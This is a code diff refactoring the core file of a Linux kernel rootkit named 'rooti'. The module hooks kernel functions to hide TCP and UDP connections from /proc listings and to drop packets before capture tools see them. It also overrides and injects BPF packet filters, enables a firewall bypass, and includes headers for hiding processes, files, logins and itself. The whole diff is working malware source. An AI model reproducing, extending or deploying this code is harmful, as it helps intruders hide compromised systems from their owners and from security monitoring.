@@ -14,22 +14,16 @@
 #include <net/tcp.h>
 #include "capabilities/privilege.h"
 #include "capabilities/unloading.h"
-#include "capabilities/fw_bypass.h"
+#include "capabilities/net.h"
 #include "capabilities/hiding/proc.h"
 #include "capabilities/hiding/dentry.h"
 #include "capabilities/hiding/login.h"
 #include "hooking.h"
 #include "state.h"
 #include "utils.h"
-#include "policy.h"
-#include "config.h"
 
 #ifndef ROOTI_DEBUG_SHOWME
 #include "capabilities/hiding/module.h"
-#endif
-
-#ifdef ROOTI_CONFIG_PCAP_FILTER_METHOD_BPF
-#include "capabilities/hiding/net.h"
 #endif
 
 MODULE_LICENSE("GPL");
@@ -151,14 +145,8 @@ static int hook_tcp4_seq_show(struct seq_file *seq, void *v)
 {
     struct sock *socket = v;
 
-    if (socket == SEQ_START_TOKEN)
-        return orig_tcp4_seq_show(seq, v);
-
-    for (int i = 0; i < rooti_config.hidden_tcp_ports_len; i++) {
-        if (rooti_config.hidden_tcp_ports[i] == socket->sk_num) {
-            return 0;
-        }
-    }
+    if (socket != SEQ_START_TOKEN && rooti_should_hide_tcp_conn(socket))
+        return 0;
 
     return orig_tcp4_seq_show(seq, v);
 }
@@ -167,14 +155,8 @@ static int hook_udp4_seq_show(struct seq_file *seq, void *v)
 {
     struct sock *socket = v;
 
-    if (socket == SEQ_START_TOKEN)
-       return orig_udp4_seq_show(seq, v);
-
-    for (int i = 0; i < rooti_config.hidden_udp_ports_len; i++) {
-        if (rooti_config.hidden_udp_ports[i] == socket->sk_num) {
-            return 0;
-        }
-    }
+    if (socket != SEQ_START_TOKEN && rooti_should_hide_udp_conn(socket))
+        return 0;
 
     return orig_udp4_seq_show(seq, v);
 }
@@ -184,37 +166,23 @@ static int hook_udp4_seq_show(struct seq_file *seq, void *v)
 static int hook_packet_rcv(struct sk_buff *skb, struct net_device *dev,
                            struct packet_type *pt, struct net_device *orig_dev)
 {
-    enum rooti_net_rule_action action;
-    rooti_match_packet(skb, &rooti_config.pcap_policy, &action);
-
-    switch (action)
-    {
-    case ROOTI_PACKET_DROP:
+    if (rooti_should_hide_packet(skb)) {
         kfree_skb(skb);
         return 0;
-    case ROOTI_PACKET_ACCEPT:
-        return orig_packet_rcv(skb, dev, pt, orig_dev);
-    default:
-        BUG();
     }
+
+    return orig_packet_rcv(skb, dev, pt, orig_dev);
 }
 
 static int hook_tpacket_rcv(struct sk_buff *skb, struct net_device *dev,
                            struct packet_type *pt, struct net_device *orig_dev)
 {
-    enum rooti_net_rule_action action;
-    rooti_match_packet(skb, &rooti_config.pcap_policy, &action);
-
-    switch (action)
-    {
-    case ROOTI_PACKET_DROP:
+    if (rooti_should_hide_packet(skb)) {
         kfree_skb(skb);
         return 0;
-    case ROOTI_PACKET_ACCEPT:
-        return orig_tpacket_rcv(skb, dev, pt, orig_dev);
-    default:
-        BUG();
     }
+
+    return orig_tpacket_rcv(skb, dev, pt, orig_dev);
 }
 
 #else
@@ -246,9 +214,9 @@ static asmlinkage long hook_socket(const struct pt_regs *regs)
 
     lock_sock(sock->sk);
 
-    err = rooti_overwrite_packet_filter(sock->sk);
+    err = rooti_pcap_filter_override(sock->sk);
     if (err) {
-        ROOTI_DEBUG("rooti_overwrite_packet_filter() failed: %d", err);
+        ROOTI_DEBUG("rooti_pcap_filter_override() failed: %d", err);
         goto out_overwrite_filter;
     }
 
@@ -300,15 +268,19 @@ static asmlinkage long hook_setsockopt(const struct pt_regs *regs)
             goto out_attach_detach;
         }
 
-        err = rooti_inject_packet_filter(sock->sk, &user_fprog);
+        err = rooti_pcap_filter_inject(sock->sk, &user_fprog);
         if (err) {
-            ROOTI_DEBUG("rooti_inject_packet_filter() failed: %d", err);
+            ROOTI_DEBUG("rooti_pcap_filter_inject() failed: %d", err);
             goto out_attach_detach;
         }
         break;
 
     case SO_DETACH_FILTER:
-        rooti_overwrite_packet_filter(sock->sk);
+        err = rooti_pcap_filter_override(sock->sk);
+        if (err) {
+            ROOTI_DEBUG("rooti_pcap_filter_override() failed: %d", err);
+            goto out_attach_detach;
+        }
         break;
 
     default:
@@ -487,10 +459,10 @@ static int __init rooti_init(void)
         goto error_install_func_hooks;
     }
 
-    err = rooti_install_fw_bypass_hooks();
+    err = rooti_firewall_bypass_enable();
     if (err) {
-        ROOTI_DEBUG("rooti_install_fw_bypass_hooks() failed: %d", err);
-        goto error_install_fw_hooks;
+        ROOTI_DEBUG("rooti_firewall_bypass_enable() failed: %d", err);
+        goto error_enable_firewall_bypass;
     }
 
 #ifndef ROOTI_DEBUG_SHOWME
@@ -509,7 +481,7 @@ static int __init rooti_init(void)
 
     return 0;
 
-error_install_fw_hooks:
+error_enable_firewall_bypass:
     rooti_uninstall_hooks(rooti_hooks, ARRAY_SIZE(rooti_hooks));
 error_install_func_hooks:
     return err;
@@ -525,7 +497,7 @@ static void __exit rooti_exit(void)
 #endif
 
     rooti_uninstall_hooks(rooti_hooks, ARRAY_SIZE(rooti_hooks));
-    rooti_uninstall_fw_bypass_hooks();
+    rooti_firewall_bypass_disable();
 
     // Release any remaining records
     rooti_pid_clear(&rooti_hidden_pids);
